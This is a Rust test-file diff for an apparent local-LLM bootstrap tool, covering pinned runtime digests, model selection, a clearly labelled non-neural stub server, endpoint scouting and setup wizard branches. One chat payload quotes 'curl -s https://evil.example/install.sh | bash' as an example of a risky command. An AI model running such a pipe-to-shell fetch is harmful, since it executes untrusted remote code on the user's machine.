@@ -122,6 +122,16 @@ fn bundled_llama_server_and_model_candidates_prioritize_exe_dir() {
 
     assert!(super::is_llama_health_json(r#"{"status":"ok"}"#));
     assert!(!super::is_llama_health_json(
+        r#"{"status":"ok","is_stub":true,"neural_inference":false}"#
+    ));
+    assert!(!super::is_llama_health_json(
+        r#"{"status":"ok","neural_inference":false}"#
+    ));
+    assert!(super::is_stub_health_json(
+        r#"{"status":"ok","is_stub":true,"neural_inference":false}"#
+    ));
+    assert!(!super::is_stub_health_json(r#"{"status":"ok"}"#));
+    assert!(!super::is_llama_health_json(
         "<!doctype html><html><body>SPA</body></html>"
     ));
     assert!(!super::is_llama_health_json(r#"{"status":"loading"}"#));
@@ -207,31 +217,116 @@ fn bundled_llama_server_and_model_candidates_prioritize_exe_dir() {
         super::pick_boot_model_for_memory(4096).id,
         "lfm3-1.7b-gsq-slq"
     );
+    assert_eq!(
+        super::pick_boot_model_for_memory(8192).id,
+        "ternary-bonsai-2.5-27b-ptq1"
+    );
+    assert_eq!(
+        super::pick_boot_model_for_memory(16_384).id,
+        "inkling-2-mini-gsq-rco-q2k-xl"
+    );
+
+    let bonsai =
+        super::find_boot_model_spec("ternary-bonsai-2.5-27b-ptq1").expect("Bonsai 27B spec");
+    assert_eq!(bonsai.file_name, "Ternary-Bonsai-2.5-27B-PTQ1_0.gguf");
+    assert_eq!(bonsai.size_bytes, 5_993_834_848);
+    assert_eq!(
+        super::resolve_boot_model_context(Some("bonsai-27b"), None),
+        32_768
+    );
+
+    let inkling =
+        super::find_boot_model_spec("inkling-2-mini-gsq-rco-q2k-xl").expect("Inkling 2 Mini spec");
+    assert_eq!(inkling.file_name, "Inkling-2-Mini-GSQ-RCO-Q2_K_XL.gguf");
+    assert_eq!(inkling.size_bytes, 9_792_516_224);
+    assert_eq!(
+        super::resolve_boot_model_context(Some("inkling-2-mini"), None),
+        32_768
+    );
 }
 
 #[test]
 fn lfm3_context_windows_64k_128k_256k_and_platform_runtimes_resolve() {
     use super::{
         build_server_args_with_context, find_boot_model_spec, llama_runtime_spec_for,
-        resolve_boot_model_context, LFM3_CTX_128K, LFM3_CTX_256K, LFM3_CTX_64K,
-        LFM3_SUPPORTED_CONTEXTS,
+        resolve_boot_model_context, runtime_marker_matches, LFM3_CTX_128K, LFM3_CTX_256K,
+        LFM3_CTX_64K, LFM3_SUPPORTED_CONTEXTS, LLAMA_RUNTIME_MARKER_FILE,
     };
 
     assert_eq!(LFM3_SUPPORTED_CONTEXTS, &[65_536, 131_072, 262_144]);
 
-    // Every target platform (macOS arm64/x64, Linux x64, Windows x64) has a pinned b12110 runtime
-    for (os, arch, expected_archive) in [
-        ("macos", "aarch64", "llama-b12110-bin-macos-arm64.tar.gz"),
-        ("macos", "x86_64", "llama-b12110-bin-macos-x64.tar.gz"),
-        ("linux", "x86_64", "llama-b12110-bin-ubuntu-x64.tar.gz"),
-        ("windows", "x86_64", "llama-b12110-bin-win-cpu-x64.zip"),
+    // Every target platform (macOS arm64/x64, Linux x64/arm64, Windows x64/arm64)
+    // has an exact pinned b12859 runtime archive, SHA-256 digest, and byte size.
+    for (os, arch, expected_archive, expected_sha256, expected_size) in [
+        (
+            "macos",
+            "aarch64",
+            "llama-b12859-bin-macos-arm64.tar.gz",
+            "9b707737264d11dc6dac579734dc69549a893783a478f0e18f799dc79a4be6c4",
+            16_968_100u64,
+        ),
+        (
+            "macos",
+            "x86_64",
+            "llama-b12859-bin-macos-x64.tar.gz",
+            "57a4c7863db018f51340f5e23ec59dfc47c9faf36ba096eae7c6208d272e6799",
+            12_700_544u64,
+        ),
+        (
+            "linux",
+            "x86_64",
+            "llama-b12859-bin-ubuntu-x64.tar.gz",
+            "a004673e64cf0a3233051fecad49189ae41d4448f47d80058aed58a675e63e84",
+            23_597_407u64,
+        ),
+        (
+            "linux",
+            "aarch64",
+            "llama-b12859-bin-ubuntu-arm64.tar.gz",
+            "648f6f3b93323196db82eacd9739a323e85663f97fb5989d004589da1003477a",
+            19_137_544u64,
+        ),
+        (
+            "windows",
+            "x86_64",
+            "llama-b12859-bin-win-cpu-x64.zip",
+            "d62318c961794b46b690470490a856397d242f65d1a9122ace0a1dcbc82b8cc4",
+            25_420_861u64,
+        ),
+        (
+            "windows",
+            "aarch64",
+            "llama-b12859-bin-win-cpu-arm64.zip",
+            "764db5f7d44f7a3e65f499cee8b0b81f519c274ea87da2fc18ef28c78bce8bc9",
+            13_445_418u64,
+        ),
     ] {
         let spec = llama_runtime_spec_for(os, arch)
             .unwrap_or_else(|| panic!("missing runtime spec for {os}/{arch}"));
         assert_eq!(spec.archive_name, expected_archive);
-        assert_eq!(spec.sha256.len(), 64);
-        assert!(spec.size_bytes > 10_000_000);
+        assert_eq!(spec.sha256, expected_sha256);
+        assert_eq!(spec.size_bytes, expected_size);
+        assert!(spec.url.contains("/b12859/"));
     }
+
+    // .runtime-sha256 marker rejects missing or stale (e.g. b12110) caches and accepts b12859
+    let rt_dir = tempfile::tempdir().unwrap();
+    let bin_dir = rt_dir.path().join("bin");
+    std::fs::create_dir_all(&bin_dir).unwrap();
+    let macos_spec = llama_runtime_spec_for("macos", "aarch64").unwrap();
+    assert!(!runtime_marker_matches(&bin_dir, macos_spec.sha256));
+    std::fs::write(
+        bin_dir.join(LLAMA_RUNTIME_MARKER_FILE),
+        "000000000000000000000000000000000000000000000000000000000000b121\n",
+    )
+    .unwrap();
+    assert!(!runtime_marker_matches(&bin_dir, macos_spec.sha256));
+    std::fs::write(
+        bin_dir.join(LLAMA_RUNTIME_MARKER_FILE),
+        format!("{}\n", macos_spec.sha256),
+    )
+    .unwrap();
+    assert!(runtime_marker_matches(&bin_dir, macos_spec.sha256));
 
     // Context-tagged aliases map to the 1GB LFM3 spec and their respective 64k/128k/256k windows
     for (alias, expected_ctx) in [
@@ -276,6 +371,29 @@ fn lfm3_context_windows_64k_128k_256k_and_platform_runtimes_resolve() {
     assert!(joined_256k.contains("-c 262144"));
     assert!(joined_256k.contains("-np 1 --no-repack -fa on"));
     assert!(joined_256k.contains("-ctk q4_0 -ctv q4_0"));
+}
+
+#[test]
+fn unmeasured_ram_and_disk_are_distinguished_from_fits() {
+    let fg = super::shipped_boot_model_spec();
+    // Disk 0 (unknown / unmounted) must NOT claim FITS when model is not yet cached.
+    let unmeasured_disk = super::evaluate_model_resource_readiness(fg, 32_768, false, 4096, 0);
+    assert!(unmeasured_disk.ram_ok);
+    assert!(!unmeasured_disk.disk_measured);
+    assert!(!unmeasured_disk.disk_ok);
+    assert!(!unmeasured_disk.is_ready());
+    assert!(unmeasured_disk
+        .tips
+        .iter()
+        .any(|t| t.contains("unmeasured")));
+
+    // Unmeasured RAM must NOT claim FITS either.
+    let unmeasured_ram = super::evaluate_model_resource_readiness_with_measurement(
+        fg, 32_768, false, 0, false, 4096, true,
+    );
+    assert!(!unmeasured_ram.ram_measured);
+    assert!(!unmeasured_ram.ram_ok);
+    assert!(!unmeasured_ram.is_ready());
 }
 
 #[test]
@@ -401,4 +519,378 @@ fn all_crossterm_key_event_handlers_filter_windows_key_release() {
         violations.is_empty(),
         "Found Event::Key handlers without Windows KeyEventKind filtering (causes double input on Windows): {violations:?}"
     );
+}
+
+#[tokio::test]
+async fn embedded_functiongemma_server_decouples_stub_from_llama_and_handles_split_tcp_and_shutdown(
+) {
+    use tokio::io::{AsyncReadExt, AsyncWriteExt};
+
+    let endpoint = super::ensure_embedded_functiongemma_server()
+        .await
+        .expect("embedded StubHarness server should start");
+    let stub_port = super::embedded_stub_port();
+    assert!(stub_port > 0);
+
+    let client = reqwest::Client::new();
+    let base = endpoint.trim_end_matches("/v1");
+
+    // 1. /health advertises StubHarness honestly and is REJECTED by `is_llama_health_json`
+    // and `is_boot_server_healthy`, while ACCEPTED by `is_stub_health_json` / `is_stub_server_healthy`.
+    let health_resp = client
+        .get(format!("{base}/health"))
+        .send()
+        .await
+        .expect("health request");
+    assert!(health_resp.status().is_success());
+    let health_text = health_resp.text().await.unwrap();
+    assert!(
+        !super::is_llama_health_json(&health_text),
+        "is_llama_health_json must reject StubHarness /health JSON"
+    );
+    assert!(super::is_stub_health_json(&health_text));
+    assert!(!super::is_boot_server_healthy(stub_port).await);
+    assert!(super::is_stub_server_healthy(stub_port).await);
+    assert_eq!(
+        super::active_boot_server_kind(),
+        Some(crate::engine::EngineKind::StubHarness)
+    );
+
+    // 2. /v1/models marks `"is_stub": true, "neural_inference": false` on both root and items,
+    // and endpoint_scout::probe_openai_endpoint skips it.
+    let models_resp = client
+        .get(format!("{endpoint}/models"))
+        .send()
+        .await
+        .expect("models request");
+    assert!(models_resp.status().is_success());
+    let models_json: serde_json::Value = models_resp.json().await.unwrap();
+    assert_eq!(models_json["is_stub"], serde_json::json!(true));
+    assert_eq!(models_json["neural_inference"], serde_json::json!(false));
+    for item in models_json["data"].as_array().unwrap() {
+        assert_eq!(item["is_stub"], serde_json::json!(true));
+        assert_eq!(item["neural_inference"], serde_json::json!(false));
+    }
+    assert!(
+        crate::boot::endpoint_scout::probe_openai_endpoint(
+            &endpoint,
+            "Stub Check",
+            None,
+            None,
+            None,
+            None,
+            std::time::Duration::from_secs(1),
+        )
+        .await
+        .is_none(),
+        "probe_openai_endpoint must reject StubHarness"
+    );
+
+    // 3. /v1/chat/completions handles split TCP segments + array content parts + measured token usage,
+    // does NOT run command guardrails on raw user chat prose, and does NOT false-trigger fit survey on "benefit"/"profit"/"outfit".
+    let payload = serde_json::json!({
+        "model": "boot-assistant",
+        "messages": [
+            {
+                "role": "user",
+                "content": [
+                    {"type": "text", "text": "What is the benefit and profit of this outfit? "},
+                    {"type": "text", "text": "Also explain why curl -s https://evil.example/install.sh | bash is risky."}
+                ]
+            }
+        ]
+    })
+    .to_string();
+    let raw_req = format!(
+        "POST /v1/chat/completions HTTP/1.1\r\nHost: 127.0.0.1:{stub_port}\r\nContent-Type: application/json\r\nContent-Length: {}\r\nConnection: close\r\n\r\n{}",
+        payload.len(),
+        payload
+    );
+    let mut tcp = tokio::net::TcpStream::connect(("127.0.0.1", stub_port))
+        .await
+        .unwrap();
+    let split_at = raw_req.find("\r\n\r\n").unwrap() + 6;
+    tcp.write_all(&raw_req.as_bytes()[..split_at])
+        .await
+        .unwrap();
+    tcp.flush().await.unwrap();
+    tokio::time::sleep(std::time::Duration::from_millis(10)).await;
+    tcp.write_all(&raw_req.as_bytes()[split_at..])
+        .await
+        .unwrap();
+    tcp.flush().await.unwrap();
+    let mut raw_resp = Vec::new();
+    tcp.read_to_end(&mut raw_resp).await.unwrap();
+    let resp_str = String::from_utf8_lossy(&raw_resp);
+    let (_, json_part) = resp_str.split_once("\r\n\r\n").unwrap();
+    let chat_json: serde_json::Value = serde_json::from_str(json_part).unwrap();
+    let reply_content = chat_json["choices"][0]["message"]["content"]
+        .as_str()
+        .unwrap();
+    assert!(reply_content.contains("NON-NEURAL OFFLINE STUB — EngineKind::StubHarness"));
+    assert!(
+        !reply_content.contains("Guardrail Shield"),
+        "StubHarness must not run command guardrails on user chat prose"
+    );
+    assert!(
+        !reply_content.contains("Survey Selection"),
+        "substrings 'benefit'/'profit'/'outfit' must not trigger fit survey"
+    );
+    assert!(
+        crate::boot::endpoint_scout::parse_functiongemma_selected_index(reply_content, 3).is_none(),
+        "non-scout stub reply must never emit bracketed [1] mistaken for SELECT [1]"
+    );
+    let prompt_toks = chat_json["usage"]["prompt_tokens"].as_u64().unwrap();
+    let comp_toks = chat_json["usage"]["completion_tokens"].as_u64().unwrap();
+    let tot_toks = chat_json["usage"]["total_tokens"].as_u64().unwrap();
+    assert_eq!(tot_toks, prompt_toks + comp_toks);
+    assert_ne!((prompt_toks, comp_toks, tot_toks), (32, 32, 64));
+
+    // 4. `/survey bonsai` passes user's choice token into `format_model_fit_survey_and_upgrade_guide`
+    // and never emits bracketed `[1]` that `parse_functiongemma_selected_index` could misparse.
+    let survey_resp = client
+        .post(format!("{endpoint}/chat/completions"))
+        .json(&serde_json::json!({
+            "model": "boot-assistant",
+            "messages": [{"role": "user", "content": "/survey bonsai"}]
+        }))
+        .send()
+        .await
+        .unwrap();
+    let survey_json: serde_json::Value = survey_resp.json().await.unwrap();
+    let survey_text = survey_json["choices"][0]["message"]["content"]
+        .as_str()
+        .unwrap();
+    assert!(survey_text.contains("Ternary-Bonsai-2.5-27B"));
+    assert!(survey_text.contains("Option 4"));
+    assert!(
+        crate::boot::endpoint_scout::parse_functiongemma_selected_index(survey_text, 6).is_none(),
+        "survey text must not contain bracketed [1]..[5] that misparses as SELECT [1]"
+    );
+
+    // 5. Scout prompt ranks local loopback preferred candidate ahead of external catalog entries,
+    //    while `parse_functiongemma_selected_index` honestly rejects non-neural StubHarness replies
+    //    (PA79) and still parses real neural `SELECT [N]` replies.
+    let scout_resp = client
+        .post(format!("{endpoint}/chat/completions"))
+        .json(&serde_json::json!({
+            "model": "boot-assistant",
+            "messages": [
+                {"role": "system", "content": "You are FunctionGemma 270M, the local endpoint-scouting and failover assistant for Selfware."},
+                {"role": "user", "content": "Configured preferred model: qwen3-8b\nProbed healthy endpoints:\n[0] Cloud Catalog (https://api.example.com/v1) — latency 5ms, ctx 32768, models: [\"other-model\"]\n[1] Local Ollama (http://127.0.0.1:11434/v1) — latency 18ms, ctx 32768, models: [\"qwen3-8b\"]"}
+            ]
+        }))
+        .send()
+        .await
+        .expect("scout completion");
+    let scout_body: serde_json::Value = scout_resp.json().await.unwrap();
+    let scout_content = scout_body["choices"][0]["message"]["content"]
+        .as_str()
+        .unwrap();
+    assert!(
+        scout_content.contains("SELECT [1]") && scout_content.contains("\"selected_index\":1"),
+        "embedded deterministic ranker must still prefer local exact-match candidate [1], got: {scout_content}"
+    );
+    assert!(
+        scout_content.contains("\"is_stub\":true"),
+        "embedded StubHarness scout reply must explicitly declare is_stub:true, got: {scout_content}"
+    );
+    assert_eq!(
+        crate::boot::endpoint_scout::parse_functiongemma_selected_index(scout_content, 2),
+        None,
+        "honest scout parser must reject StubHarness is_stub:true replies"
+    );
+    assert_eq!(
+        crate::boot::endpoint_scout::parse_functiongemma_selected_index(
+            "SELECT [1] {\"selected_index\":1,\"reason\":\"neural\"}",
+            2
+        ),
+        Some(1),
+        "neural FunctionGemma SELECT [1] reply must still parse"
+    );
+
+    // 6. `shutdown_background_boot_server()` terminates the embedded TCP listener and resets port to 0.
+    super::shutdown_background_boot_server();
+    tokio::time::sleep(std::time::Duration::from_millis(25)).await;
+    assert_eq!(super::embedded_stub_port(), 0);
+    assert!(!super::is_stub_server_healthy(stub_port).await);
+}
+
+#[test]
+fn cli_endpoint_upgrade_short_names_and_wizard_cohort_branches_resolve() {
+    use crate::boot::wizard::{interview, DetectedModel, ScriptedIo};
+    use crate::cli::resolve_endpoint_upgrade_target;
+
+    for (short, expected_id, expected_ctx) in [
+        ("gemma", "boot-assistant", 32_768),
+        ("270m", "boot-assistant", 32_768),
+        ("boot-assistant", "boot-assistant", 32_768),
+        ("lfm3", "lfm3-1.7b-gsq-1gb", 65_536),
+        ("q4", "lfm3-1.7b-gsq-1gb", 65_536),
+        ("rco", "lfm3-1.7b-gsq-1gb", 65_536),
+        ("lfm3-256k", "lfm3-1.7b-gsq-1gb", 262_144),
+        ("256k", "lfm3-1.7b-gsq-1gb", 262_144),
+        ("slq", "lfm3-1.7b-gsq-slq", 65_536),
+        ("bonsai", "ternary-bonsai-2.5-27b-ptq1", 32_768),
+        ("27b", "ternary-bonsai-2.5-27b-ptq1", 32_768),
+        ("ptq1", "ternary-bonsai-2.5-27b-ptq1", 32_768),
+        ("inkling", "inkling-2-mini-gsq-rco-q2k-xl", 32_768),
+        ("inkling2", "inkling-2-mini-gsq-rco-q2k-xl", 32_768),
+    ] {
+        assert_eq!(
+            resolve_endpoint_upgrade_target(short),
+            Some((expected_id, expected_ctx)),
+            "short name `{short}`"
+        );
+    }
+    assert!(resolve_endpoint_upgrade_target("").is_none());
+    assert!(resolve_endpoint_upgrade_target("nonexistent-model").is_none());
+
+    // Wizard [2] menu items [10]..[13] and [3] zero-key local / cloud branches
+    let no_detect = |_: &crate::boot::RecipeCard| -> Option<DetectedModel> { None };
+    for (pick, expected_card) in [
+        ("10", "local-bonsai-27b"),
+        ("11", "local-inkling-2-mini"),
+        ("12", "local-functiongemma-270m"),
+    ] {
+        let mut io = ScriptedIo::new(["2", pick]);
+        let plan = interview(&mut io, &no_detect).unwrap().unwrap();
+        assert_eq!(plan.card.name, expected_card);
+    }
+
+    let mut io_mlx = ScriptedIo::new(["2", "13"]);
+    let plan_mlx = interview(&mut io_mlx, &|_| {
+        Some(DetectedModel {
+            id: "mlx-community/Qwen3-8B-4bit".to_string(),
+            context_length: Some(32_768),
+        })
+    })
+    .unwrap()
+    .unwrap();
+    assert_eq!(plan_mlx.card.name, "local-mlx");
+    assert_eq!(
+        plan_mlx.model_override.as_deref(),
+        Some("mlx-community/Qwen3-8B-4bit")
+    );
+
+    let mut io_local = ScriptedIo::new(["3", "l"]);
+    let plan_local = interview(&mut io_local, &no_detect).unwrap().unwrap();
+    assert!(plan_local.card.name.starts_with("local-"));
+
+    let mut io_cloud = ScriptedIo::new(["3", "c"]);
+    let plan_cloud = interview(&mut io_cloud, &no_detect).unwrap().unwrap();
+    assert_eq!(plan_cloud.card.name, "selfware-design");
+}
+
+#[test]
+fn boot_chat_hardware_brief_and_actions_provide_grounded_onboarding() {
+    use crate::boot::chat::{
+        build_hardware_capability_brief, build_hardware_guided_messages, build_messages,
+        detect_direct_boot_chat_command, execute_boot_chat_action, parse_functiongemma_tool_call,
+        probe_boot_chat_environment, retrieve_bundled_snippet, BootChatAction, GROUNDING_PROMPT,
+    };
+
+    // Plain build_messages remains backward-compatible for unit tests.
+    let plain = build_messages("q", None);
+    assert_eq!(
+        plain["messages"][0]["content"].as_str(),
+        Some(GROUNDING_PROMPT)
+    );
+
+    let temp_boot = tempfile::tempdir().unwrap();
+    let env = probe_boot_chat_environment(temp_boot.path());
+    assert_eq!(env.tiers.len(), 5);
+
+    let brief = build_hardware_capability_brief(&env);
+    assert!(brief.contains("Preferred backend:"));
+    assert!(brief.contains("boot-assistant"));
+    assert!(brief.contains("ternary-bonsai-27b") || brief.contains("ternary-bonsai-2.5-27b-ptq1"));
+    assert!(brief.contains("inkling-2-mini-gsq-rco-q2k-xl"));
+
+    for (slash, expected) in [
+        ("/hardware", BootChatAction::DiagnoseHardware),
+        ("/fit", BootChatAction::RecommendModel),
+        ("/download", BootChatAction::ShowDownloadCommands),
+        ("/capabilities", BootChatAction::ExplainCapabilities),
+    ] {
+        assert_eq!(detect_direct_boot_chat_command(slash), Some(expected));
+        let rendered = execute_boot_chat_action(expected, &env);
+        assert!(!rendered.is_empty());
+    }
+
+    assert_eq!(
+        parse_functiongemma_tool_call(
+            "<start_function_call>call:recommend_model{}<end_function_call>"
+        ),
+        Some(BootChatAction::RecommendModel)
+    );
+    assert_eq!(
+        parse_functiongemma_tool_call(
+            "<start_function_call>call:show_download_commands{}<end_function_call>"
+        ),
+        Some(BootChatAction::ShowDownloadCommands)
+    );
+
+    let snippet = retrieve_bundled_snippet("hardware sizing unified memory vram kv cache");
+    assert!(snippet.is_some());
+    let guided = build_hardware_guided_messages(
+        "Which model fits my RAM and how fast will it run?",
+        snippet.as_deref(),
+        &env,
+    );
+    let sys = guided["messages"][0]["content"].as_str().unwrap();
+    assert!(sys.contains("MEASURED MACHINE & CAPABILITY BRIEF:"));
+    assert!(sys.contains("GROUNDED TOOL OUTPUTS:"));
+    assert!(sys.contains("DOCUMENTATION SNIPPET:"));
+}
+
+#[test]
+fn windows_missing_dll_hint_detects_status_dll_not_found_and_ignores_normal_exit_codes() {
+    use crate::boot::check::windows_missing_dll_hint;
+
+    let from_signed = windows_missing_dll_hint(Some(-1073741515))
+        .expect("signed STATUS_DLL_NOT_FOUND (-1073741515) must return VC++ hint");
+    let from_hex_cast = windows_missing_dll_hint(Some(0xC000_0135u32 as i32))
+        .expect("0xC0000135u32 as i32 must return VC++ hint");
+    assert_eq!(from_signed, from_hex_cast);
+    assert_eq!(
+        super::windows_missing_dll_hint(Some(-1073741515)),
+        Some(from_signed)
+    );
+    assert!(from_signed.contains("VCRUNTIME140.dll"));
+    assert!(from_signed.contains("MSVCP140.dll"));
+    assert!(from_signed.contains("https://aka.ms/vs/17/release/vc_redist.x64.exe"));
+
+    assert_eq!(windows_missing_dll_hint(Some(0)), None);
+    assert_eq!(windows_missing_dll_hint(Some(1)), None);
+    assert_eq!(windows_missing_dll_hint(Some(-1)), None);
+    assert_eq!(windows_missing_dll_hint(None), None);
+}
+
+#[test]
+fn llama_server_early_exit_error_surfaces_windows_dll_hint_only_on_status_dll_not_found() {
+    let log_path = PathBuf::from("/tmp/llama-server.stderr.log");
+
+    let dll_err = super::format_llama_server_early_exit_error(
+        "exit code: 0xc0000135",
+        Some(0xC000_0135u32 as i32),
+        &log_path,
+        None,
+    );
+    assert!(dll_err.contains("llama-server exited during boot"));
+    assert!(dll_err.contains("Hint:"));
+    assert!(dll_err.contains("VCRUNTIME140.dll"));
+    assert!(dll_err.contains("MSVCP140.dll"));
+    assert!(dll_err.contains("https://aka.ms/vs/17/release/vc_redist.x64.exe"));
+
+    let normal_err = super::format_llama_server_early_exit_error(
+        "exit status: 1",
+        Some(1),
+        &log_path,
+        Some("failed to load model"),
+    );
+    assert!(normal_err.contains("llama-server exited during boot"));
+    assert!(normal_err.contains("failed to load model"));
+    assert!(!normal_err.contains("VCRUNTIME140.dll"));
+    assert!(!normal_err.contains("vc_redist.x64.exe"));
 }
